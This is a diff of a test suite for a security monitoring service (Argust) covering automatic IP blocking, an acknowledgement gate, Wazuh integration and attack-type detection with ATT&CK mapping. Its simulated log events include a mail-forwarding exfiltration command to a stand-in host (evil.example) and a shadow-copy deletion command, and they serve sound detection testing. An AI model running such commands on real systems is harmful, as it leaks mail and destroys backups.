@@ -11,7 +11,7 @@
  *     single public attacking address, outside the allowlist, within its rate
  *     limit — every block audited, expiring, and undoable;
  *   - the Wazuh manager receives exactly its own workspace's list, signed, and
- *     Legion's own block events never come back as alerts.
+ *     Argust's own block events never come back as alerts.
  */
 import { describe, it, expect, beforeAll, beforeEach, afterAll } from "vitest";
 import request from "supertest";
@@ -29,13 +29,14 @@ import { isPublicAddress, parseAllowlist, AUTO_PER_HOUR } from "../src/blocklist
 import { manipulationSignals } from "../src/ai-safety.js";
 import { parentTechniques } from "../src/campaigns.js";
 import type { User } from "../src/types.js";
+import { THREAT_SIGNS } from "@legion/agent-identity";
 import { issueCredential, sendSigned, type TestCredential } from "./helpers/webhook.js";
 
 let tenantA: string, tenantB: string;
 let adminA: User, analystA: User;
 let credA: TestCredential, credB: TestCredential;
 const savedMode = config.deploymentMode;
-// Public addresses (documentation ranges are deliberately NOT public to Legion).
+// Public addresses (documentation ranges are deliberately NOT public to Argust).
 const ATTACKER = "45.155.205.12";
 const OTHER = "91.240.118.7";
 
@@ -193,7 +194,7 @@ describe("automatic blocking", () => {
 
   it("is OFF by default: the campaign is reported, nothing is blocked", async () => {
     expect((await request(app).get("/security/auto-response").set("Authorization", bearer(analystA)).expect(200)).body)
-      .toEqual({ mode: "off", minutes: 60, allowlist: "" });
+      .toEqual({ mode: "off", minutes: 60, allowlist: "", acknowledged: false });
     await attack();
     expect(await campaigns(tenantA)).toHaveLength(1);
     expect(await activeBlocks(tenantA)).toHaveLength(0);
@@ -201,7 +202,7 @@ describe("automatic blocking", () => {
   });
 
   it("when ON, blocks the attacking public address for the set time, audited, and the manager gets it", async () => {
-    await setAuto({ mode: "auto", minutes: 30 }).expect(200);
+    await setAuto({ acknowledge: true, mode: "auto", minutes: 30 }).expect(200);
     await attack();
     const [b] = await activeBlocks(tenantA);
     expect(b).toMatchObject({ ip: ATTACKER, created_by: null });
@@ -218,7 +219,7 @@ describe("automatic blocking", () => {
   });
 
   it("never blocks a private address, an allowlisted one, or for a swarm (the subject is your host)", async () => {
-    await setAuto({ mode: "auto", allowlist: `${OTHER}, 185.0.0.0/16` }).expect(200);
+    await setAuto({ acknowledge: true, mode: "auto", allowlist: `${OTHER}, 185.0.0.0/16` }).expect(200);
     await attack("10.20.30.40");
     await attack(OTHER);
     await attack("185.0.4.4");
@@ -228,7 +229,7 @@ describe("automatic blocking", () => {
   });
 
   it("stops after its hourly limit, so a flood of fake campaigns cannot block the internet", async () => {
-    await setAuto({ mode: "auto" }).expect(200);
+    await setAuto({ acknowledge: true, mode: "auto" }).expect(200);
     for (let i = 0; i < AUTO_PER_HOUR; i++) {
       await query("INSERT INTO ip_blocks (tenant_id, id, ip, reason, expires_at) VALUES ($1, $2, $3, 'earlier', now() + interval '1 hour')",
         [tenantA, randomUUID(), `77.88.${Math.floor(i / 250)}.${(i % 250) + 1}`]);
@@ -306,8 +307,8 @@ describe("the Wazuh manager's side", () => {
     await request(app).post("/security-events/blocklist").set("content-type", "application/json").send('{"action":"sync-blocklist"}').expect(401);
   });
 
-  it("Legion's own block, as Wazuh records it, never comes back as an alert", async () => {
-    await send(credA, event({ groups: ["legion", "legion_response"], log: "Legion automatic response: block" }));
+  it("Argust's own block, as Wazuh records it, never comes back as an alert", async () => {
+    await send(credA, event({ groups: ["legion", "legion_response"], log: "Argust automatic response: block" }));
     expect((await query("SELECT count(*)::int AS n FROM alerts WHERE tenant_id = $1", [tenantA])).rows[0].n).toBe(0);
   });
 });
@@ -322,7 +323,7 @@ describe("what counts as a public address", () => {
   });
 });
 
-describe("the seven most dangerous attack types, as they reach Legion", () => {
+describe("the seven most dangerous attack types, as they reach Argust", () => {
   const hostEvent = (host: string, log: string, extra: Parameters<typeof event>[0] = {}) => event({ ip: null, host, mitre: [], log, ...extra });
   const rules = async () => (await campaigns(tenantA)).map((c) => `${c.rule}:${c.subject}`);
 
@@ -354,6 +355,16 @@ describe("the seven most dangerous attack types, as they reach Legion", () => {
     // A second sign on the same account joins the same campaign: one alert, not two.
     await send(credA, hostEvent("o365", 'Azure AD: MFA method removed "UserId": "dana@acme.example"'));
     expect(await correlationAlerts(tenantA)).toHaveLength(1);
+  });
+
+  it("F-11: the alert names the ATT&CK techniques the matched signs prove (forwarding rule T1114, MFA removed T1556)", async () => {
+    await send(credA, hostEvent("o365", 'Office 365: New-InboxRule -Name x -ForwardTo pay@evil.example "UserId": "dana@acme.example"'));
+    const [a] = await correlationAlerts(tenantA);
+    expect(a.mitre_technique).toContain("T1114");
+    const [c] = await campaigns(tenantA);
+    expect(c.techniques).toContain("T1114");
+    await send(credA, hostEvent("o365", 'Azure AD: MFA method removed "UserId": "dana@acme.example"'));
+    expect((await campaigns(tenantA))[0].techniques).toEqual(expect.arrayContaining(["T1114", "T1556"]));
   });
 
   it("a real Microsoft 365 audit event (no full_log, details in data) is recognised as a mailbox takeover", async () => {
@@ -426,7 +437,7 @@ describe("the seven most dangerous attack types, as they reach Legion", () => {
   });
 
   it("automatic blocking never acts on these: they are about hosts and accounts, not one attacking address", async () => {
-    await setAuto({ mode: "auto" }).expect(200);
+    await setAuto({ acknowledge: true, mode: "auto" }).expect(200);
     await send(credA, event({ ip: ATTACKER, host: "fs-03", mitre: [], log: "vssadmin.exe delete shadows /all" }));
     expect((await campaigns(tenantA)).map((c) => c.rule)).toEqual(["ransomware"]);
     expect(await activeBlocks(tenantA)).toEqual([]);
@@ -442,13 +453,16 @@ describe("the seven most dangerous attack types, as they reach Legion", () => {
     await query("ALTER TABLE attack_campaigns DROP CONSTRAINT IF EXISTS attack_campaigns_rule_check");
     await query("ALTER TABLE attack_campaigns ADD CONSTRAINT attack_campaigns_rule_check CHECK (rule IN ('rapid_chain','wide_sweep','swarm','velocity','ai_manipulation'))");
     await expect(query("INSERT INTO attack_campaigns (tenant_id, id, rule, subject) VALUES ($1, 'CMP-OLD', 'ransomware', 'x')", [tenantA])).rejects.toThrow();
+    // An older installation's schema was built from older schema files: its
+    // recorded fingerprint differs from the current one (migrations.test.ts).
+    await query("UPDATE legion_schema_state SET fingerprint = 'from-an-older-release' WHERE id = 1");
     await migrate();
     await query("INSERT INTO attack_campaigns (tenant_id, id, rule, subject) VALUES ($1, 'CMP-NEW', 'ransomware', 'x')", [tenantA]);
     await expect(query("INSERT INTO attack_campaigns (tenant_id, id, rule, subject) VALUES ($1, 'CMP-BAD', 'made_up', 'x')", [tenantA])).rejects.toThrow();
   });
 });
 
-describe("threat coverage: what Legion sees of the seven attack types", () => {
+describe("threat coverage: what Argust sees of the seven attack types", () => {
   const cover = async (u: User) => (await request(app).get("/security/coverage").set("Authorization", bearer(u)).expect(200)).body;
 
   it("with nothing connected, it says it is blind — it does not claim protection", async () => {
@@ -526,7 +540,7 @@ describe("stopping unauthorized access", () => {
   });
 
   it("with automatic response on, both are STOPPED: the attacking address is blocked and the manager is told", async () => {
-    await setAuto({ mode: "auto" }).expect(200);
+    await setAuto({ acknowledge: true, mode: "auto" }).expect(200);
     for (let i = 0; i < 3; i++) await send(credA, login(false, "dana"));
     await send(credA, login(true, "dana"));
     const blocks = await activeBlocks(tenantA);
@@ -537,7 +551,7 @@ describe("stopping unauthorized access", () => {
   });
 
   it("the same account broken into again from ANOTHER address: that address is blocked too (the campaign already exists)", async () => {
-    await setAuto({ mode: "auto" }).expect(200);
+    await setAuto({ acknowledge: true, mode: "auto" }).expect(200);
     for (let i = 0; i < 3; i++) await send(credA, login(false, "dana"));
     await send(credA, login(true, "dana"));
     for (let i = 0; i < 3; i++) await send(credA, login(false, "dana", OTHER));
@@ -549,7 +563,7 @@ describe("stopping unauthorized access", () => {
     expect(audited.sort()).toEqual([ATTACKER, OTHER].sort());
   });
 
-  it("while a password-attack campaign for an address is active, further failures from it are not re-analysed (a flood must not make Legion slower)", async () => {
+  it("while a password-attack campaign for an address is active, further failures from it are not re-analysed (a flood must not make Argust slower)", async () => {
     for (let i = 0; i < 10; i++) await send(credA, login(false, "root"));
     expect(await rulesOf()).toEqual(["credential_attack"]);
     const before = (await campaigns(tenantA))[0];
@@ -560,9 +574,51 @@ describe("stopping unauthorized access", () => {
   });
 
   it("from a private address it is reported, never blocked (it could be your own office)", async () => {
-    await setAuto({ mode: "auto" }).expect(200);
+    await setAuto({ acknowledge: true, mode: "auto" }).expect(200);
     for (let i = 0; i < 10; i++) await send(credA, login(false, "root", "10.0.0.7"));
     expect(await rulesOf()).toEqual(["credential_attack"]);
     expect(await activeBlocks(tenantA)).toEqual([]);
+  });
+});
+
+describe("written acknowledgement before automatic blocking", () => {
+  it("refuses auto mode until the notice is acknowledged, records it once, and re-asks on a new notice version", async () => {
+    const plain = () => request(app).patch("/security/auto-response").set("Authorization", bearer(adminA));
+    const refused = await plain().send({ mode: "auto" });
+    expect(refused.status).toBe(400);
+    expect(refused.body.code).toBe("acknowledgement_required");
+    expect((await plain().send({ mode: "off" })).status).toBe(200);
+
+    await plain().send({ mode: "auto", acknowledge: true }).expect(200);
+    const row = (await query("SELECT auto_block_ack_by, auto_block_ack_version, auto_block_ack_at FROM tenants WHERE id = $1", [tenantA])).rows[0] as Record<string, unknown>;
+    expect(row.auto_block_ack_by).toBeTruthy();
+    expect(row.auto_block_ack_version).toBe("1");
+    expect(row.auto_block_ack_at).toBeTruthy();
+    expect(Number((await query("SELECT count(*) AS n FROM audit_log WHERE tenant_id = $1 AND action = 'security.auto_block_acknowledged'", [tenantA])).rows[0]!.n)).toBe(1);
+
+    await plain().send({ mode: "off" }).expect(200);
+    await plain().send({ mode: "auto" }).expect(200);           // no second prompt
+
+    await query("UPDATE tenants SET auto_block_ack_version = '0' WHERE id = $1", [tenantA]);
+    await plain().send({ mode: "off" }).expect(200);
+    expect((await plain().send({ mode: "auto" })).status).toBe(400);   // the notice changed
+  });
+});
+
+describe("F-11: ATT&CK mapping of Argust's own signs", () => {
+  // Strong signs that deliberately name no technique: the text does not prove one.
+  const WITHOUT_TECHNIQUE: Record<string, string> = {
+    integrity_failure: "a failed signature or checksum may be corruption or a bad mirror, not an attack technique",
+  };
+  it("every strong sign names a valid ATT&CK technique id, or is a reviewed exception", () => {
+    for (const sign of THREAT_SIGNS.filter((x) => x.strong)) {
+      if (WITHOUT_TECHNIQUE[sign.id]) { expect(sign.technique).toBeUndefined(); continue; }
+      expect(sign.technique, sign.id).toMatch(/^T\d{4}$/);
+    }
+  });
+  it("weak signs that are too generic name none", () => {
+    for (const id of ["file_change", "overload", "persistence", "software_install"]) {
+      expect(THREAT_SIGNS.find((x) => x.id === id)?.technique, id).toBeUndefined();
+    }
   });
 });
